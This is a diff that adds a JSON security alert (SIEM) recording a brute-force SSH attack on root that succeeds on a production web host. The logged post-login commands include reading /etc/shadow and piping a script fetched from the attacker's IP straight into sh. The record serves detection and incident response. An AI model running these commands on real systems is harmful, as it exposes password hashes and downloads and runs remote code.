@@ -1,0 +1,24 @@
+{
+  "alert_id": "SIEM-2026-08459",
+  "timestamp": "2026-12-19T06:42:10Z",
+  "rule_name": "Multiple Failed SSH Logins Followed by Successful Root Authentication",
+  "source": "Linux Auth Log (/var/log/auth.log) via Wazuh",
+  "host": {
+    "hostname": "PROD-WEB-03",
+    "internal_ip": "192.168.10.24",
+    "os": "Ubuntu 24.04 LTS"
+  },
+  "authentication": {
+    "target_user": "root",
+    "failed_attempts_last_5m": 87,
+    "final_status": "Accepted password",
+    "auth_method": "password",
+    "source_ip": "185.220.101.1",
+    "destination_port": 22
+  },
+  "post_auth_commands": [
+    "uname -a",
+    "cat /etc/shadow",
+    "curl -s http://185.220.101.1/linpeas.sh | sh"
+  ]
+}
